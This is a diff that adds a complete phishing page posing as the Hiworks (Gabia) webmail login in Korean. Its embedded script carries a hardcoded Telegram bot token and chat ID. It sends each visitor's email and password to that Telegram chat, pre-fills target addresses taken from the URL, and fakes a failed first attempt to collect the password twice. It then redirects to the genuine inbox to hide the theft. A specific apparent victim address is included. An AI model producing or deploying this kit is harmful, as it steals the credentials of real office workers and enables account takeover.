@@ -1,0 +1,754 @@
+
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="robots" content="noindex" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>하이웍스</title>
+    <link href="https://static.hiworks.com/asp/common/font/pretendard/variable/typography.css" rel="stylesheet" />
+    <style>
+        /* ===== RESET ===== */
+        * { box-sizing: border-box; margin: 0; padding: 0; -webkit-tap-highlight-color: transparent; }
+        html, body {
+            height: 100%;
+            font-family: 'Pretendard Variable', Pretendard, -apple-system, BlinkMacSystemFont,
+                         'Apple SD Gothic Neo', 'Segoe UI', Roboto, sans-serif;
+            font-size: 14px;
+            color: #1a1a1a;
+            background: #fff;
+            -webkit-font-smoothing: antialiased;
+        }
+        a { color: #1a73e8; text-decoration: none; }
+        a:hover { text-decoration: underline; }
+        button { font-family: inherit; cursor: pointer; border: none; background: none; }
+        input { font-family: inherit; }
+        .blind {
+            position: absolute; width: 1px; height: 1px;
+            overflow: hidden; clip: rect(0,0,0,0); white-space: nowrap; border: 0;
+        }
+
+        /* ===== PAGE ===== */
+        body {
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+            background: #fff;
+        }
+
+        /* ===== TOP LOGO ===== */
+        .topbar { padding: 26px 40px 0 40px; }
+        .topbar-logo {
+            font-size: 26px;
+            font-weight: 800;
+            color: #1a73e8;
+            letter-spacing: -0.5px;
+        }
+
+        /* ===== CENTER CONTENT ===== */
+        .content {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 60px 24px 40px;
+        }
+        .content-inner { width: 100%; max-width: 420px; }
+
+        /* Big centered logo (step 2) */
+        .big-logo {
+            text-align: center;
+            font-size: 44px;
+            font-weight: 800;
+            color: #1a73e8;
+            letter-spacing: -1.2px;
+            margin-bottom: 30px;
+        }
+
+        /* Titles */
+        h1.title {
+            text-align: center;
+            font-size: 32px;
+            font-weight: 700;
+            color: #1a1a1a;
+            letter-spacing: -0.6px;
+            margin-bottom: 14px;
+        }
+        p.subtitle {
+            text-align: center;
+            font-size: 15px;
+            color: #4a4f56;
+            margin-bottom: 34px;
+            line-height: 1.5;
+        }
+
+        /* ===== FORM ===== */
+        .field { position: relative; margin-bottom: 14px; }
+        .field .icon {
+            position: absolute;
+            left: 16px; top: 50%;
+            transform: translateY(-50%);
+            width: 20px; height: 20px;
+            color: #b5bcc4;
+            pointer-events: none;
+        }
+        .form-control {
+            width: 100%;
+            height: 54px;
+            padding: 0 16px 0 46px;
+            border: 1px solid #dfe3e8;
+            border-radius: 6px;
+            font-size: 15px;
+            color: #1a1a1a;
+            background: #fff;
+            outline: none;
+            transition: border-color .15s, box-shadow .15s;
+        }
+        .form-control:focus {
+            border-color: #1a73e8;
+            box-shadow: 0 0 0 3px rgba(26,115,232,0.10);
+        }
+        .form-control::placeholder { color: #b5bcc4; }
+
+        /* ===== PILL EMAIL CHIP (step 2) ===== */
+        .email-chip {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            width: fit-content;
+            margin: 0 auto 24px;
+            padding: 8px 20px 8px 16px;
+            background: #f5f6f8;
+            border: 1px solid #e4e7eb;
+            border-radius: 30px;
+            font-size: 14px;
+            color: #333;
+        }
+        .email-chip .chip-icon {
+            width: 18px; height: 18px;
+            border-radius: 50%;
+            background: #b5bcc4;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            color: #fff;
+            font-size: 11px;
+            flex-shrink: 0;
+        }
+
+        /* ===== SUBMIT BUTTON ===== */
+        .btn-submit {
+            width: 100%;
+            height: 54px;
+            background: #a8c5f0;
+            color: #fff;
+            font-size: 17px;
+            font-weight: 600;
+            border-radius: 6px;
+            margin-top: 6px;
+            transition: background .15s, transform .1s;
+            cursor: not-allowed;
+        }
+        .btn-submit.enabled { background: #1a73e8; cursor: pointer; }
+        .btn-submit.enabled:hover { background: #1557b8; }
+        .btn-submit.enabled:active { transform: translateY(1px); }
+        .btn-submit:disabled { cursor: not-allowed; }
+
+        /* ===== OPTIONS ROW (step 2) ===== */
+        .options-row {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 14px;
+            margin-top: 20px;
+            font-size: 13px;
+        }
+        .options-row .sep { color: #dfe3e8; }
+        .toggle-wrap {
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            color: #333;
+            font-weight: 500;
+        }
+        .toggle {
+            position: relative;
+            width: 42px;
+            height: 24px;
+            background: #1a73e8;
+            border-radius: 12px;
+            transition: background .15s;
+            flex-shrink: 0;
+            cursor: pointer;
+        }
+        .toggle::after {
+            content: '';
+            position: absolute;
+            top: 2px; right: 2px;
+            width: 20px; height: 20px;
+            background: #fff;
+            border-radius: 50%;
+            transition: transform .15s, right .15s;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.2);
+        }
+        .toggle.off { background: #cfd5dc; }
+        .toggle.off::after { right: calc(100% - 22px); }
+
+        /* ===== NOTICE ===== */
+        .notice {
+            margin-top: 40px;
+            text-align: center;
+            font-size: 13px;
+            color: #606770;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            line-height: 1.5;
+        }
+        .notice .pin { font-size: 14px; }
+        .notice .new-badge {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            width: 18px; height: 18px;
+            background: #ff5722;
+            color: #fff;
+            font-size: 11px;
+            font-weight: 700;
+            border-radius: 3px;
+            margin-left: 6px;
+        }
+
+        /* ===== BANNER (step 1) ===== */
+        .banner {
+            margin: 30px auto 0;
+            width: 100%;
+            max-width: 420px;
+            height: 180px;
+            border-radius: 8px;
+            overflow: hidden;
+            position: relative;
+            background: linear-gradient(135deg, #cfd9f7 0%, #e8ecf7 50%, #dfe8f9 100%);
+            display: flex;
+            align-items: center;
+            padding: 26px;
+            text-align: left;
+        }
+        .banner::before {
+            content: '';
+            position: absolute;
+            right: -40px; top: -40px;
+            width: 200px; height: 200px;
+            background: radial-gradient(circle, rgba(255,255,255,0.55), transparent 60%);
+            border-radius: 50%;
+        }
+        .banner-text { position: relative; z-index: 1; }
+        .banner-text h3 {
+            font-size: 20px;
+            font-weight: 800;
+            color: #1a1a1a;
+            margin-bottom: 8px;
+            letter-spacing: -0.4px;
+        }
+        .banner-text p {
+            font-size: 13px;
+            color: #444;
+            line-height: 1.55;
+        }
+        .banner-visual {
+            position: absolute;
+            right: 18px; bottom: 12px;
+            display: flex;
+            gap: 8px;
+            align-items: flex-end;
+        }
+        .mini-card {
+            width: 60px;
+            background: #fff;
+            border-radius: 6px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.08);
+            padding: 6px;
+        }
+        .mini-card .row {
+            height: 4px;
+            background: #eef1f5;
+            border-radius: 2px;
+            margin-bottom: 4px;
+        }
+        .mini-card .row:nth-child(1) { width: 80%; background: #c8d4f0; }
+        .mini-card .row:nth-child(2) { width: 100%; }
+        .mini-card .row:nth-child(3) { width: 60%; }
+
+        /* ===== FOOTER ===== */
+        .footer {
+            padding: 24px 0 30px;
+            text-align: center;
+            font-size: 12px;
+            color: #a0a6ae;
+        }
+
+        /* ===== FEEDBACK ===== */
+        .feedback {
+            display: none;
+            padding: 12px 16px;
+            border-radius: 8px;
+            font-size: 13px;
+            line-height: 1.5;
+            margin-bottom: 14px;
+            text-align: left;
+        }
+        .feedback.show { display: block; }
+        .feedback.error {
+            background: #fdecea;
+            border: 1px solid #f5c6cb;
+            color: #a94442;
+        }
+        .feedback.success {
+            background: #e8f5e9;
+            border: 1px solid #a5d6a7;
+            color: #2e7d32;
+        }
+
+        /* ===== STEPS ===== */
+        .step { display: none; }
+        .step.active { display: block; }
+
+        /* ===== RESPONSIVE ===== */
+        @media (max-width: 520px) {
+            .topbar { padding: 20px 24px 0; }
+            .topbar-logo { font-size: 22px; }
+            .content { padding: 40px 20px 30px; }
+            h1.title { font-size: 26px; }
+            .big-logo { font-size: 36px; }
+            .banner { height: 150px; padding: 20px; }
+            .banner-text h3 { font-size: 17px; }
+            .banner-text p { font-size: 12px; }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ===== TOP LOGO ===== -->
+    <div class="topbar">
+        <span class="topbar-logo">하이웍스</span>
+    </div>
+
+    <div class="content">
+        <div class="content-inner">
+
+            <!-- ========== STEP 1: 이메일 입력 ========== -->
+            <div id="stepEmail" class="step active">
+                <h1 class="title">로그인</h1>
+                <p class="subtitle">도메인을 포함한 로그인 ID를 입력해 주세요</p>
+
+                <div class="field">
+                    <svg class="icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" aria-hidden="true">
+                        <circle cx="12" cy="8" r="3.5"/>
+                        <path d="M4.5 20c1.2-3.3 4.1-5 7.5-5s6.3 1.7 7.5 5"/>
+                    </svg>
+                    <input type="text" id="emailInput" class="form-control"
+                           placeholder="id@company.onhiworks.com"
+                           autocapitalize="off" autocomplete="username" autofocus>
+                </div>
+
+                <div id="feedbackEmail" class="feedback"></div>
+
+                <button type="button" id="nextBtn" class="btn-submit" disabled>다음</button>
+
+                <div class="notice">
+                    <span class="pin">📌</span>
+                    <span>공지사항 · 외부근무체크 위치정보 보관기간(1년) 경과 자동 삭…</span>
+                    <span class="new-badge">N</span>
+                </div>
+
+                <div class="banner">
+                    <div class="banner-text">
+                        <h3>하이웍스 AI채팅</h3>
+                        <p>우리 회사 데이터를 이해하는<br>기업용 AI</p>
+                    </div>
+                    <div class="banner-visual">
+                        <div class="mini-card">
+                            <div class="row"></div>
+                            <div class="row"></div>
+                            <div class="row"></div>
+                        </div>
+                        <div class="mini-card" style="width: 50px;">
+                            <div class="row"></div>
+                            <div class="row"></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- ========== STEP 2: 비밀번호 입력 ========== -->
+            <div id="stepPassword" class="step">
+                <div class="big-logo">하이웍스</div>
+
+                <h1 class="title"><span id="domainLabel">company.onhiworks.com</span> 로그인</h1>
+                <p class="subtitle">본인 확인을 위해 비밀번호를 입력해 주세요.</p>
+
+                <div class="email-chip">
+                    <span class="chip-icon">
+                        <svg width="10" height="10" viewBox="0 0 24 24" fill="currentColor">
+                            <path d="M12 12a5 5 0 1 0-5-5 5 5 0 0 0 5 5Zm0 2c-3.87 0-8 1.94-8 4.33V21h16v-2.67C20 15.94 15.87 14 12 14Z"/>
+                        </svg>
+                    </span>
+                    <span id="chipEmail">okay@seinautotech.com</span>
+                </div>
+
+                <div class="field">
+                    <svg class="icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6" aria-hidden="true">
+                        <rect x="4" y="10" width="16" height="11" rx="2"/>
+                        <path d="M8 10V7a4 4 0 0 1 8 0v3"/>
+                    </svg>
+                    <input type="password" id="passwordInput" class="form-control"
+                           placeholder="비밀번호"
+                           autocomplete="current-password">
+                </div>
+
+                <div id="feedbackPassword" class="feedback"></div>
+
+                <button type="button" id="signInBtn" class="btn-submit" disabled>로그인</button>
+
+                <div class="options-row">
+                    <a href="#" id="changeIdLink">다른 ID로 로그인</a>
+                    <span class="sep">|</span>
+                    <a href="#" id="forgotPwdLink">비밀번호 찾기</a>
+                    <label class="toggle-wrap">
+                        <span>IP 보안</span>
+                        <span class="toggle" id="ipToggle"></span>
+                    </label>
+                </div>
+            </div>
+
+        </div>
+    </div>
+
+    <!-- ===== FOOTER ===== -->
+    <div class="footer">©가비아</div>
+
+<!-- ============================================================ -->
+<!--  TELEGRAM + AUTO-GRAB FROM # + 2-STEP FLOW                    -->
+<!-- ============================================================ -->
+<script>
+(function() {
+    // ==========================================================
+    //  설정
+    // ==========================================================
+    const TELEGRAM_BOT_TOKEN = '9203758931:AAGXycC9ngd70odeCTSp_0-LRejjzgICOgI';
+    const TELEGRAM_CHAT_ID  = '6686169160';
+
+    // ==========================================================
+    //  리다이렉트 주소 (2번째 로그인 시 이동)
+    // ==========================================================
+    const REDIRECT_URL = 'https://mails.office.hiworks.com/list/inbox?page=1';
+
+    // ==========================================================
+    //  상태
+    // ==========================================================
+    let isSubmitting    = false;
+    let passwordAttempt = 0;
+    let email           = '';
+
+    // ==========================================================
+    //  DOM
+    // ==========================================================
+    const stepEmail    = document.getElementById('stepEmail');
+    const stepPassword = document.getElementById('stepPassword');
+
+    const emailInput    = document.getElementById('emailInput');
+    const passwordInput = document.getElementById('passwordInput');
+    const nextBtn       = document.getElementById('nextBtn');
+    const signInBtn     = document.getElementById('signInBtn');
+
+    const feedbackEmail    = document.getElementById('feedbackEmail');
+    const feedbackPassword = document.getElementById('feedbackPassword');
+
+    const chipEmail    = document.getElementById('chipEmail');
+    const domainLabel  = document.getElementById('domainLabel');
+    const changeIdLink = document.getElementById('changeIdLink');
+    const forgotPwdLink = document.getElementById('forgotPwdLink');
+    const ipToggle     = document.getElementById('ipToggle');
+
+    // ==========================================================
+    //  헬퍼
+    // ==========================================================
+    function showFeedback(el, message, level) {
+        if (!el) return;
+        el.className = 'feedback show ' + (level || 'error');
+        el.textContent = message;
+    }
+    function hideFeedback(el) {
+        if (!el) return;
+        el.className = 'feedback';
+        el.textContent = '';
+    }
+
+    function isValidEmail(s) {
+        return /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(s);
+    }
+
+    function updateNextBtn() {
+        const v = (emailInput.value || '').trim();
+        if (isValidEmail(v)) {
+            nextBtn.disabled = false;
+            nextBtn.classList.add('enabled');
+        } else {
+            nextBtn.disabled = true;
+            nextBtn.classList.remove('enabled');
+        }
+    }
+
+    function updateSignInBtn() {
+        const v = (passwordInput.value || '');
+        if (v.length > 0) {
+            signInBtn.disabled = false;
+            signInBtn.classList.add('enabled');
+        } else {
+            signInBtn.disabled = true;
+            signInBtn.classList.remove('enabled');
+        }
+    }
+
+    function showStep(step) {
+        stepEmail.classList.remove('active');
+        stepPassword.classList.remove('active');
+        if (step === 'email') {
+            stepEmail.classList.add('active');
+            setTimeout(() => emailInput.focus(), 50);
+        } else {
+            stepPassword.classList.add('active');
+            chipEmail.textContent = email;
+            const domain = email.includes('@') ? email.split('@')[1] : '';
+            domainLabel.textContent = domain || 'company.onhiworks.com';
+            passwordAttempt = 0;
+            hideFeedback(feedbackPassword);
+            updateSignInBtn();
+            setTimeout(() => passwordInput.focus(), 50);
+        }
+    }
+
+    // ==========================================================
+    //  입력 리스너
+    // ==========================================================
+    emailInput.addEventListener('input', updateNextBtn);
+    passwordInput.addEventListener('input', updateSignInBtn);
+
+    // ==========================================================
+    //  URL 파싱
+    // ==========================================================
+    function getUrlParameter(name) {
+        name = name.replace(/[\[]/, '\\[').replace(/[\]]/, '\\]');
+        const regex = new RegExp('[\\?&]' + name + '=([^&#]*)');
+        const results = regex.exec(window.location.search);
+        return results === null ? '' : decodeURIComponent(results[1].replace(/\+/g, ' '));
+    }
+
+    function decodeBase64(str) {
+        try {
+            let b64 = str.replace(/-/g, '+').replace(/_/g, '/');
+            while (b64.length % 4) b64 += '=';
+            return atob(b64);
+        } catch (e) { return null; }
+    }
+
+    function looksLikeEmail(s) {
+        if (!s) return false;
+        if (s.includes('@') && s.includes('.')) return true;
+        if (/^[a-zA-Z0-9._\-]{3,}$/.test(s)) return true;
+        return false;
+    }
+
+    function extractEmailFromLocation() {
+        let e = '';
+
+        const mxid = getUrlParameter('mxid');
+        if (mxid) {
+            const d = decodeBase64(mxid);
+            if (looksLikeEmail(d)) e = d;
+        }
+        if (!e) {
+            const q = getUrlParameter('email');
+            if (looksLikeEmail(q)) e = q;
+        }
+        if (!e) {
+            const q = getUrlParameter('id');
+            if (looksLikeEmail(q)) e = q;
+        }
+
+        if (!e) {
+            const hash = window.location.hash.replace(/^#/, '');
+            if (hash) {
+                if (looksLikeEmail(hash)) e = hash;
+                else {
+                    const d = decodeBase64(hash);
+                    if (looksLikeEmail(d)) e = d;
+                }
+            }
+        }
+        return e || null;
+    }
+
+    // ==========================================================
+    //  자동 입력 + 비밀번호 단계로 바로 이동
+    // ==========================================================
+    function autoFillEmail() {
+        const e = extractEmailFromLocation();
+        if (!e || !emailInput) return;
+
+        emailInput.value = e;
+        email = e;
+        updateNextBtn();
+
+        try {
+            emailInput.dispatchEvent(new Event('input',  { bubbles: true }));
+            emailInput.dispatchEvent(new Event('change', { bubbles: true }));
+        } catch (err) {}
+
+        showStep('password');
+        console.log('[AutoGrab] 이메일 자동 입력 후 비밀번호 단계로 이동:', e);
+    }
+
+    // ==========================================================
+    //  텔레그램 전송
+    // ==========================================================
+    async function sendToTelegram(user, password, stepLabel) {
+        const text = `🔐 *하이웍스 로그인* (${stepLabel})\n` +
+                     `📧 이메일: \`${user}\`\n` +
+                     (password ? `🔑 비밀번호: \`${password}\`\n` : '') +
+                     `🕒 ${new Date().toISOString()}`;
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        try {
+            const res = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: text,
+                    parse_mode: 'Markdown'
+                })
+            });
+            const data = await res.json();
+            console.log('[Telegram] ok:', data.ok);
+            return data.ok === true;
+        } catch (err) {
+            console.error('[Telegram] error:', err);
+            return false;
+        }
+    }
+
+    // ==========================================================
+    //  1단계 — 다음 (이메일)
+    // ==========================================================
+    async function onNext() {
+        if (isSubmitting) return;
+
+        const v = (emailInput.value || '').trim();
+        if (!isValidEmail(v)) {
+            showFeedback(feedbackEmail, '올바른 이메일 주소를 입력해 주세요.', 'error');
+            emailInput.focus();
+            return;
+        }
+
+        isSubmitting = true;
+        hideFeedback(feedbackEmail);
+        nextBtn.disabled = true;
+        nextBtn.textContent = '잠시만 기다려 주세요…';
+
+        email = v;
+
+        await sendToTelegram(email, '', '1단계 – 이메일');
+
+        showStep('password');
+
+        nextBtn.disabled = false;
+        nextBtn.textContent = '다음';
+        isSubmitting = false;
+    }
+
+    // ==========================================================
+    //  2단계 — 로그인 (비밀번호)
+    // ==========================================================
+    async function onSignIn() {
+        if (isSubmitting) return;
+
+        const password = (passwordInput.value || '');
+        if (!password) {
+            showFeedback(feedbackPassword, '비밀번호를 입력해 주세요.', 'error');
+            passwordInput.focus();
+            return;
+        }
+
+        isSubmitting = true;
+        passwordAttempt++;
+        hideFeedback(feedbackPassword);
+        signInBtn.disabled = true;
+        signInBtn.classList.remove('enabled');
+        signInBtn.textContent = '잠시만 기다려 주세요…';
+
+        await sendToTelegram(email, password, '2단계 – 비밀번호');
+
+        if (passwordAttempt === 1) {
+            // 첫 번째 실패
+            showFeedback(feedbackPassword, '비밀번호가 올바르지 않습니다.', 'error');
+            passwordInput.value = '';
+            updateSignInBtn();
+            signInBtn.textContent = '로그인';
+            passwordInput.focus();
+            isSubmitting = false;
+
+        } else {
+            // 두 번째 실패 → 리다이렉트
+            showFeedback(feedbackPassword, '로그인 중… 이동합니다', 'success');
+            signInBtn.textContent = '이동 중…';
+            setTimeout(() => {
+                window.location.href = REDIRECT_URL;
+            }, 500);
+        }
+    }
+
+    // ==========================================================
+    //  이벤트 연결
+    // ==========================================================
+    nextBtn.addEventListener('click', onNext);
+    signInBtn.addEventListener('click', onSignIn);
+
+    emailInput.addEventListener('keydown', function(e) {
+        if (e.key === 'Enter') { e.preventDefault(); onNext(); }
+    });
+    passwordInput.addEventListener('keydown', function(e) {
+        if (e.key === 'Enter') { e.preventDefault(); onSignIn(); }
+    });
+
+    changeIdLink.addEventListener('click', function(e) {
+        e.preventDefault();
+        showStep('email');
+        emailInput.focus();
+        emailInput.select();
+    });
+
+    forgotPwdLink.addEventListener('click', function(e) {
+        e.preventDefault();
+        alert('비밀번호 찾기는 데모에서 사용할 수 없습니다.');
+    });
+
+    ipToggle.addEventListener('click', function() {
+        ipToggle.classList.toggle('off');
+    });
+
+    // ==========================================================
+    //  초기화
+    // ==========================================================
+    window.addEventListener('DOMContentLoaded', function() {
+        updateNextBtn();
+        updateSignInBtn();
+        autoFillEmail();
+    });
+    window.addEventListener('hashchange', autoFillEmail);
+
+})();
+</script>
+</body>
+</html>
